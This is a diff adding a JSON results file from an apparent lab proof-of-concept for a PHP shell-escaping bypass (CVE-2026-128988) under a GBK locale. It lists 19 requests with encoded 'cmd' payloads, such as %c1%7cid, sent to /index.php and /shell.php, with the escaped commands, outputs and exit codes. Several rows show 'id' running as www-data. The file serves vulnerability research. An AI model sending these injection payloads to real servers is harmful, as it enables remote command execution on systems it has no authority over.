@@ -1,0 +1,430 @@
+{
+ "arm": "vuln",
+ "container": "ff-php-128988-vuln",
+ "cve": "CVE-2026-128988",
+ "generated_by": "lab/php-128988/poc.py --record-arms",
+ "image": "php:8.4.26-apache",
+ "locale": "zh_CN.GBK",
+ "requests": 19,
+ "rows": [
+  {
+   "answers": {
+    "arg_esc_hex": "27c17c696427",
+    "cmd_esc_hex": "c17c6964",
+    "command": "/bin/echo LABAPP \\xc1|id",
+    "exec_out": "uid=33(www-data) gid=33(www-data) groups=33(www-data)",
+    "exit": "0",
+    "value_hex": "c17c6964"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c17c696427",
+    "x-lab-cmd-esc": "c17c6964",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-pipe-id",
+   "status": 200,
+   "target": "/index.php?cmd=%c1%7cid"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c17c696427",
+    "cmd_esc_hex": "c17c6964",
+    "command": "/bin/echo LABAPP \\xc1|id",
+    "exec_out": "uid=33(www-data) gid=33(www-data) groups=33(www-data)",
+    "exit": "0",
+    "value_hex": "c17c6964"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c17c696427",
+    "x-lab-cmd-esc": "c17c6964",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-pipe-id",
+   "status": 200,
+   "target": "/shell.php?cmd=%c1%7cid"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c15c27",
+    "cmd_esc_hex": "c15c",
+    "command": "/bin/echo LABAPP \\xc1\\",
+    "exec_out": "LABAPP \\xc1 2",
+    "exit": "0",
+    "value_hex": "c15c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c15c27",
+    "x-lab-cmd-esc": "c15c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-bs",
+   "status": 200,
+   "target": "/index.php?cmd=%c1%5c"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c15c27",
+    "cmd_esc_hex": "c15c",
+    "command": "/bin/echo LABAPP \\xc1\\",
+    "exec_out": "LABAPP \\xc1 2",
+    "exit": "0",
+    "value_hex": "c15c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c15c27",
+    "x-lab-cmd-esc": "c15c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-bs",
+   "status": 200,
+   "target": "/shell.php?cmd=%c1%5c"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c15c27",
+    "cmd_esc_hex": "c15c",
+    "command": "/bin/echo LABAPP \\xc1\\",
+    "exec_out": "LABAPP \\xc1 2",
+    "exit": "0",
+    "value_hex": "c15c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c15c27",
+    "x-lab-cmd-esc": "c15c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-bs",
+   "status": 200,
+   "target": "/index.php?cmd=%C1%5C"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c15c696427",
+    "cmd_esc_hex": "c15c6964",
+    "command": "/bin/echo LABAPP \\xc1\\id",
+    "exec_out": "LABAPP \\xc1id",
+    "exit": "0",
+    "value_hex": "c15c6964"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c15c696427",
+    "x-lab-cmd-esc": "c15c6964",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-bs-id",
+   "status": 200,
+   "target": "/index.php?cmd=%c1%5cid"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c15c696427",
+    "cmd_esc_hex": "c15c6964",
+    "command": "/bin/echo LABAPP \\xc1\\id",
+    "exec_out": "LABAPP \\xc1id",
+    "exit": "0",
+    "value_hex": "c15c6964"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c15c696427",
+    "x-lab-cmd-esc": "c15c6964",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-bs-id",
+   "status": 200,
+   "target": "/shell.php?cmd=%c1%5cid"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c160696427",
+    "cmd_esc_hex": "c1606964",
+    "command": "/bin/echo LABAPP \\xc1`id",
+    "exec_out": "",
+    "exit": "2",
+    "value_hex": "c1606964"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c160696427",
+    "x-lab-cmd-esc": "c1606964",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-tick-id",
+   "status": 200,
+   "target": "/index.php?cmd=%c1%60id"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c160696427",
+    "cmd_esc_hex": "c1606964",
+    "command": "/bin/echo LABAPP \\xc1`id",
+    "exec_out": "",
+    "exit": "2",
+    "value_hex": "c1606964"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c160696427",
+    "x-lab-cmd-esc": "c1606964",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-tick-id",
+   "status": 200,
+   "target": "/shell.php?cmd=%c1%60id"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c16069646027",
+    "cmd_esc_hex": "c16069645c60",
+    "command": "/bin/echo LABAPP \\xc1`id\\`",
+    "exec_out": "",
+    "exit": "2",
+    "value_hex": "c160696460"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c16069646027",
+    "x-lab-cmd-esc": "c16069645c60",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-tick-id2",
+   "status": 200,
+   "target": "/index.php?cmd=%c1%60id%60"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27c16069646027",
+    "cmd_esc_hex": "c16069645c60",
+    "command": "/bin/echo LABAPP \\xc1`id\\`",
+    "exec_out": "",
+    "exit": "2",
+    "value_hex": "c160696460"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27c16069646027",
+    "x-lab-cmd-esc": "c16069645c60",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "gbk-tick-id2",
+   "status": 200,
+   "target": "/shell.php?cmd=%c1%60id%60"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27e3815c27",
+    "cmd_esc_hex": "e3815c5c",
+    "command": "/bin/echo LABAPP \\xe3\\x81\\\\",
+    "exec_out": "LABAPP \\xe3\\x81\\",
+    "exit": "0",
+    "value_hex": "e3815c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27e3815c27",
+    "x-lab-cmd-esc": "e3815c5c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "utf8-as-gbk",
+   "status": 200,
+   "target": "/index.php?cmd=%e3%81%5c"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27e3815c27",
+    "cmd_esc_hex": "e3815c5c",
+    "command": "/bin/echo LABAPP \\xe3\\x81\\\\",
+    "exec_out": "LABAPP \\xe3\\x81\\",
+    "exit": "0",
+    "value_hex": "e3815c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27e3815c27",
+    "x-lab-cmd-esc": "e3815c5c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "positive",
+   "row": "utf8-as-gbk",
+   "status": 200,
+   "target": "/shell.php?cmd=%e3%81%5c"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "277c27",
+    "cmd_esc_hex": "5c7c",
+    "command": "/bin/echo LABAPP \\|",
+    "exec_out": "LABAPP |",
+    "exit": "0",
+    "value_hex": "a17c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "277c27",
+    "x-lab-cmd-esc": "5c7c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "negative",
+   "row": "gb2312-pipe",
+   "status": 200,
+   "target": "/index.php?cmd=%a1%7c"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "275c27",
+    "cmd_esc_hex": "5c5c",
+    "command": "/bin/echo LABAPP \\\\",
+    "exec_out": "LABAPP \\",
+    "exit": "0",
+    "value_hex": "a15c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "275c27",
+    "x-lab-cmd-esc": "5c5c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "negative",
+   "row": "gb2312-bs",
+   "status": 200,
+   "target": "/index.php?cmd=%a1%5c"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "275c27",
+    "cmd_esc_hex": "5c5c",
+    "command": "/bin/echo LABAPP \\\\",
+    "exec_out": "LABAPP \\",
+    "exit": "0",
+    "value_hex": "a45c"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "275c27",
+    "x-lab-cmd-esc": "5c5c",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "negative",
+   "row": "big5-bs",
+   "status": 200,
+   "target": "/index.php?cmd=%a4%5c"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27696427",
+    "cmd_esc_hex": "6964",
+    "command": "/bin/echo LABAPP id",
+    "exec_out": "LABAPP id",
+    "exit": "0",
+    "value_hex": "6964"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27696427",
+    "x-lab-cmd-esc": "6964",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "negative",
+   "row": "id",
+   "status": 200,
+   "target": "/index.php?cmd=id"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "273b27",
+    "cmd_esc_hex": "5c3b",
+    "command": "/bin/echo LABAPP \\;",
+    "exec_out": "LABAPP ;",
+    "exit": "0",
+    "value_hex": "c13b"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "273b27",
+    "x-lab-cmd-esc": "5c3b",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "negative",
+   "row": "gbk-semi",
+   "status": 200,
+   "target": "/index.php?cmd=%c1%3b"
+  },
+  {
+   "answers": {
+    "arg_esc_hex": "27a4a227",
+    "cmd_esc_hex": "a4a2",
+    "command": "/bin/echo LABAPP \\xa4\\xa2",
+    "exec_out": "LABAPP \\xa4\\xa2",
+    "exit": "0",
+    "value_hex": "a4a2"
+   },
+   "headers": {
+    "content-type": "text/plain; charset=UTF-8",
+    "x-lab-app": "cve-2026-128988",
+    "x-lab-arg-esc": "27a4a227",
+    "x-lab-cmd-esc": "a4a2",
+    "x-lab-locale": "zh_CN.GBK",
+    "x-lab-php": "8.4.26-apache2handler"
+   },
+   "klass": "negative",
+   "row": "gbk-nonmeta",
+   "status": 200,
+   "target": "/index.php?cmd=%a4%a2"
+  }
+ ],
+ "url": "http://10.20.0.226:8140"
+}
